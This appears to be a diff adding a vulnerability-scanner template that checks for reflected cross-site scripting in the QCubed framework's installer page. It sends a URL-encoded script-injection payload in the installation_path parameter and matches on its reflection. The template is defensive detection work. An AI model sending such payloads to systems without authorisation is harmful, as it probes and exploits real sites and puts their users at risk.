@@ -1,0 +1,28 @@
+id: qcubed-xss
+info:
+  name: Qcubed - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - qcubed
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/assets/php/_devtools/installer/step_2.php?installation_path=%22%3E%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  - '{{BaseURL}}/qcubed/assets/php/_devtools/installer/step_2.php?installation_path=%22%3E%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
